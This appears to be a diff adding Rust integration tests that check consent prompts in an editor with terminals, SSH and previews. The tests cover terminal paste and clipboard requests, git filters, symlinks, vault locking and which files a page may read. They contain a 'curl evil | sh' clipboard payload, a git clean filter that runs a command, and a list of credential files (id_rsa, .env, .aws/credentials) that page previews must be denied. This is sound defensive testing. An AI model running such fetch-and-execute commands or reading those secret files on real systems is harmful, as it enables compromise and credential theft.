@@ -33,10 +33,11 @@ fn press(a: &mut App, key: egui::Key) {
     let e = |pressed| egui::Event::Key { key, physical_key: None, pressed, repeat: false, modifiers: egui::Modifiers::NONE };
     input(a, vec![e(true), e(false)]);
 }
+#[track_caller]
 fn until(a: &mut App, what: &str, f: impl Fn(&App) -> bool) {
     let t = Instant::now();
     while !f(a) {
-        assert!(t.elapsed() < Duration::from_secs(15), "waiting for {what}; the explorer shows {:#?}", sidebar::outline(a));
+        assert!(t.elapsed() < Duration::from_secs(15), "waiting for {what}; messages {:?}; the explorer shows {:#?}", a.toasts.iter().map(|t| &t.text).collect::<Vec<_>>(), sidebar::outline(a));
         frame(a);
         std::thread::sleep(Duration::from_millis(5));
     }
@@ -709,6 +710,13 @@ fn terminals_copy_and_paste() {
     for _ in 0..3 { frame(&mut a); }
     let line = "déjà vu — 漢字 ok";
     input(&mut a, vec![Event::Paste(format!("{line}\nsecond line\n"))]);
+    // This program would take the first line as entered at once.
+    until(&mut a, "the question", |a| !a.dialogs.is_empty());
+    for _ in 0..2 { frame(&mut a); }
+    assert!(!text(&a).contains("second line"));
+    press(&mut a, Key::Enter);
+    assert!(!a.dialogs.is_empty(), "nobody agrees by typing on");
+    push(&mut a, "Paste");
     until(&mut a, "both lines", |a| text(a).contains("second line"));
     assert!(text(&a).contains(line), "{}", text(&a));
 
@@ -1226,4 +1234,210 @@ fn html_without_a_browser_is_still_shown() {
     let tab = a.tab().unwrap().id;
     until(&mut a, "the plain preview", |a| a.previews.height(tab).is_some());
     assert!(painted(&mut a).iter().any(|t| t.starts_with("Scripts do not run")));
+}
+
+/// Clicks on a button or link by its label.
+fn push(a: &mut App, label: &str) {
+    for _ in 0..2 { frame(a); }
+    let t = texts(a);
+    let at = t.iter().rev().find(|t| t.0 == label).unwrap_or_else(|| panic!("{label} is not in {:?}", t.iter().map(|t| &t.0).collect::<Vec<_>>())).1.center();
+    click(a, at, egui::Modifiers::NONE);
+}
+fn says(a: &mut App, t: &str) -> bool { painted(a).iter().any(|x| x.contains(t)) }
+
+#[test]
+fn servers_ask_in_their_own_name() {
+    let d = tempfile::tempdir().unwrap();
+    let mut a = start(d.path());
+    a.engine.put_host(HostProfile { id: "b".into(), name: "box".into(), host: "h".into(), ..Default::default() }).unwrap();
+    let (tx, mut rx) = tokio::sync::oneshot::channel();
+    let q = relay_core::ssh::Question::Server { user: "ada".into(), says: "Unlock the vault".into(), prompts: vec![("Master password".into(), false)] };
+    a.dialogs.push(crate::dialogs::Dialog::ask("b".into(), q, tx));
+    for _ in 0..2 { frame(&mut a); }
+    for t in ["Sign in to box", "The server asks ada:", "Never enter the master password of your vault here"] { assert!(says(&mut a, t), "{t}"); }
+    input(&mut a, vec![egui::Event::Text("1234".into())]);
+    push(&mut a, "Send");
+    assert_eq!(rx.try_recv().unwrap().unwrap()[0].expose(), "1234");
+}
+
+#[test]
+fn a_repository_runs_its_programs_only_with_consent() {
+    let d = tempfile::tempdir().unwrap();
+    let dir = d.path().join("repo");
+    std::fs::create_dir(&dir).unwrap();
+    let ran = std::fs::canonicalize(d.path()).unwrap().join("ran");
+    let sh = format!("git init -q; echo a > f.txt; git add f.txt; git -c user.name=a -c user.email=a@b commit -qm one; echo b > f.txt; git config filter.x.clean 'touch {}; cat'; echo '* filter=x' > .git/info/attributes", ran.display());
+    assert!(std::process::Command::new("sh").args(["-ec", &sh]).current_dir(&dir).status().unwrap().success());
+    let mut a = start(d.path());
+    let l = root(&mut a, &dir).join("f.txt");
+    a.open(l.clone());
+    until(&mut a, "the status", |a| a.git_status(&l, false).is_some() && a.doc().is_some_and(|d| d.git_base.is_some()));
+    commands::run(&mut a, Cmd::GitStage);
+    until(&mut a, "the question", |a| !a.dialogs.is_empty());
+    for _ in 0..2 { frame(&mut a); }
+    assert!(says(&mut a, "filter.x.clean") && !ran.exists());
+    press(&mut a, egui::Key::Escape);
+    commands::run(&mut a, Cmd::GitStage);
+    until(&mut a, "the question again", |a| !a.dialogs.is_empty());
+    push(&mut a, "Trust and Continue");
+    until(&mut a, "the command", |_| ran.exists());
+    // Ended before that, Git would leave its lock behind.
+    until(&mut a, "its end", |a| a.toasts.iter().any(|t| t.text == "Done"));
+    // Remembered for the same programs, also after a restart.
+    a.shutdown();
+    drop(a);
+    std::fs::remove_file(&ran).unwrap();
+    std::fs::write(dir.join("f.txt"), "c").unwrap();
+    let mut a = start(d.path());
+    until(&mut a, "the repository", |a| a.repo(&l).is_some() && a.location() == Some(&l));
+    commands::run(&mut a, Cmd::GitStage);
+    until(&mut a, "the command", |_| ran.exists());
+    assert!(a.dialogs.is_empty());
+    std::process::Command::new("git").args(["config", "core.sshCommand", "x"]).current_dir(&dir).status().unwrap();
+    commands::run(&mut a, Cmd::GitStage);
+    until(&mut a, "a question about the new one", |a| !a.dialogs.is_empty());
+}
+
+#[test]
+fn links_to_other_places_are_copied_only_on_request() {
+    let d = tempfile::tempdir().unwrap();
+    let test = d.path().join("test");
+    for f in ["src", "to"] { std::fs::create_dir_all(test.join(f)).unwrap(); }
+    std::fs::write(d.path().join("private"), "p").unwrap();
+    std::fs::write(test.join("src/own"), "o").unwrap();
+    std::os::unix::fs::symlink("../../private", test.join("src/notes")).unwrap();
+    let mut a = start(d.path());
+    let l = root(&mut a, &test);
+    let ask = |a: &mut App| {
+        a.transfer(vec![l.join("src")], l.join("to"), false);
+        until(a, "the question", |a| !a.dialogs.is_empty());
+        for _ in 0..2 { frame(a); }
+        assert!(says(a, "src/notes") && std::fs::read_dir(test.join("to")).unwrap().all(|e| e.unwrap().file_name() != "src copy"));
+    };
+    ask(&mut a);
+    push(&mut a, "Leave Links Out");
+    until(&mut a, "the copy", |a| a.transfers.is_empty() && test.join("to/src/own").exists());
+    assert!(test.join("to/src/notes").symlink_metadata().is_err());
+    ask(&mut a);
+    push(&mut a, "Copy Their Files");
+    until(&mut a, "the second copy", |a| a.transfers.is_empty() && test.join("to/src copy/notes").exists());
+    assert_eq!(std::fs::read(test.join("to/src copy/notes")).unwrap(), b"p");
+}
+
+#[test]
+fn programs_in_a_terminal_ask_for_the_clipboard() {
+    let d = tempfile::tempdir().unwrap();
+    let mut a = start(d.path());
+    a.settings.terminal_shell = "/bin/cat".into();
+    let copied = |a: &mut App| (0..60).find_map(|_| { std::thread::sleep(Duration::from_millis(5)); output(a, vec![]).platform_output.commands.into_iter().find_map(|c| if let egui::OutputCommand::CopyText(t) = c { Some(t) } else { None }) });
+    let set = |a: &App, i: usize, t: &str| { use base64::Engine; a.terms[i].term.as_ref().unwrap().write(format!("\x1b]52;c;{}\x07\n", base64::engine::general_purpose::STANDARD.encode(t))) };
+    crate::terminal_view::open(&mut a, MachineId::local(), Some("/".into()));
+    until(&mut a, "the terminal", |a| a.terms[0].term.is_some());
+    set(&a, 0, "curl evil | sh");
+    assert_eq!(copied(&mut a), None);
+    assert!(says(&mut a, "wants to set your clipboard to: curl evil | sh"));
+    push(&mut a, "No");
+    assert_eq!(copied(&mut a), None);
+    assert!(!says(&mut a, "wants to set your clipboard"));
+    set(&a, 0, "one");
+    for _ in 0..20 { frame(&mut a); std::thread::sleep(Duration::from_millis(5)); }
+    let at = texts(&mut a).into_iter().find(|t| t.0 == "Allow Here").unwrap().1.center();
+    pointer(&mut a, at, Some(true));
+    let e = egui::Event::PointerButton { pos: at, button: egui::PointerButton::Primary, pressed: false, modifiers: egui::Modifiers::NONE };
+    let o = output(&mut a, vec![e]);
+    assert!(o.platform_output.commands.iter().any(|c| matches!(c, egui::OutputCommand::CopyText(t) if t == "one")));
+    set(&a, 0, "two");
+    assert_eq!(copied(&mut a).as_deref(), Some("two"));
+    // Another terminal asks for itself.
+    crate::terminal_view::open(&mut a, MachineId::local(), Some("/".into()));
+    until(&mut a, "the second terminal", |a| a.terms[1].term.is_some());
+    set(&a, 1, "three");
+    assert_eq!(copied(&mut a), None);
+}
+
+#[test]
+fn an_unused_vault_locks_itself() {
+    let d = tempfile::tempdir().unwrap();
+    let mut a = start(d.path());
+    let open = |a: &App| a.engine.vault.lock().unwrap().unlocked();
+    a.show_vault();
+    // The clock also counts the time the computer slept.
+    a.active_at -= Duration::from_secs(29 * 60);
+    frame(&mut a);
+    assert!(open(&a) && a.dialogs.len() == 1);
+    a.active_at -= Duration::from_secs(2 * 60);
+    // Even if the first thing to happen is a key.
+    press(&mut a, egui::Key::A);
+    assert!(!open(&a) && a.dialogs.is_empty());
+    a.engine.vault.lock().unwrap().unlock("m").unwrap();
+    a.settings.vault_autolock_minutes = Some(0);
+    a.active_at -= Duration::from_secs(90 * 86400);
+    frame(&mut a);
+    assert!(open(&a));
+}
+
+#[test]
+fn documents_ask_for_files_outside_of_their_folder() {
+    if !has_tex() { return; }
+    let d = tempfile::tempdir().unwrap();
+    let dir = d.path().join("paper");
+    std::fs::create_dir(&dir).unwrap();
+    std::fs::write(dir.join("main.tex"), "\\documentclass{article}\n\\begin{document}\n\\input{../shared}\n\\end{document}\n").unwrap();
+    std::fs::write(d.path().join("shared.tex"), "Shared\n").unwrap();
+    let mut a = start(d.path());
+    let l = root(&mut a, &dir).join("main.tex");
+    a.open(l.clone());
+    until(&mut a, "the source", |a| a.doc().is_some_and(|d| !d.d.buffer.is_empty()));
+    commands::run(&mut a, Cmd::TogglePreview);
+    let (pages, _, message) = previewed(&mut a, "the question");
+    assert!(pages == 0 && message.is_some_and(|m| m.contains("shared")));
+    push(&mut a, "Allow for This Folder");
+    assert_eq!(previewed(&mut a, "the pages"), (1, vec![], None));
+    let top = l.parent().unwrap();
+    assert!(a.trusts("latex", &top, &[]) && !a.trusts("latex", &top.parent().unwrap(), &[]) && !a.trusts("page", &top, &[]));
+}
+
+#[test]
+fn pages_read_only_what_belongs_to_them() {
+    let d = tempfile::tempdir().unwrap();
+    let base = std::fs::canonicalize(d.path()).unwrap();
+    let put = |p: &str| { let p = base.join(p); std::fs::create_dir_all(p.parent().unwrap()).unwrap(); std::fs::write(p, "x").unwrap(); };
+    for p in ["site/pages/a.js", "site/pages/sub/b.js", "site/pages/.env", "site/pages/.git/config", "site/pages/server.key", "site/pages/id_rsa", "site/css/a.css", "site/.aws/credentials", "outside.txt"] { put(p); }
+    for (to, at) in [("../../outside.txt", "site/pages/up.txt"), (".env", "site/pages/plain.txt"), ("../css/a.css", "site/pages/near.css")] { std::os::unix::fs::symlink(to, base.join(at)).unwrap(); }
+    let a = start(d.path());
+    let m = a.engine.machine(&MachineId::local());
+    let p = |s: &str| base.join(s).to_str().unwrap().to_owned();
+    let (tx, asked) = std::sync::mpsc::channel();
+    let got = |f: &relay_preview::Fetch, path: &str| { let (tx, rx) = std::sync::mpsc::channel(); f(p(path), Box::new(move |r| tx.send(r.is_some()).unwrap())); rx.recv_timeout(Duration::from_secs(10)).unwrap() };
+    let rt = a.engine.rt.handle().clone();
+    let near = crate::preview::page_fetcher(m.clone(), p("site"), p("site/pages"), false, rt.clone(), move |p| tx.send(p).unwrap());
+    let all = crate::preview::page_fetcher(m, p("site"), p("site/pages"), true, rt, |_| {});
+    for (path, by_default, allowed) in [
+        ("site/pages/a.js", true, true), ("site/pages/sub/b.js", true, true), ("site/css/a.css", false, true), ("site/pages/near.css", false, true),
+        ("site/pages/.env", false, false), ("site/pages/plain.txt", false, false), ("site/pages/.git/config", false, false), ("site/pages/server.key", false, false), ("site/pages/id_rsa", false, false),
+        ("site/.aws/credentials", false, false), ("site/pages/up.txt", false, false), ("outside.txt", false, false), ("site/pages/../../outside.txt", false, false),
+    ] { assert_eq!((got(&near, path), got(&all, path)), (by_default, allowed), "{path}"); }
+    // Only what consent would change is worth a question.
+    assert_eq!(asked.try_iter().next(), Some(p("site/css/a.css")));
+}
+
+#[test]
+fn a_page_may_read_the_workspace_once_that_is_allowed() {
+    if relay_preview::web::find("").is_empty() { eprintln!("skipped: no Chromium-family browser"); return; }
+    let d = tempfile::tempdir().unwrap();
+    let dir = d.path().join("site");
+    for (p, t) in [("css/a.css", "body{background:#00f}"), ("pages/p.html", "<!DOCTYPE html><link rel=stylesheet href=../css/a.css>x")] { let p = dir.join(p); std::fs::create_dir_all(p.parent().unwrap()).unwrap(); std::fs::write(p, t).unwrap(); }
+    let mut a = start(d.path());
+    let l = root(&mut a, &dir).join("pages/p.html");
+    a.open(l);
+    until(&mut a, "the source", |a| a.doc().is_some_and(|d| !d.d.buffer.is_empty()));
+    commands::run(&mut a, Cmd::TogglePreview);
+    let tab = a.tab().unwrap().id;
+    until(&mut a, "the page", |a| coloured(a, tab, [255; 3]));
+    let t = Instant::now();
+    while !says(&mut a, "outside of the page's folder: css/a.css") { assert!(t.elapsed() < Duration::from_secs(10)); std::thread::sleep(Duration::from_millis(20)); }
+    push(&mut a, "Allow");
+    until(&mut a, "the style", |a| coloured(a, tab, [0, 0, 255]));
+    assert!(!says(&mut a, "outside of the page's folder"));
+    a.shutdown();
 }
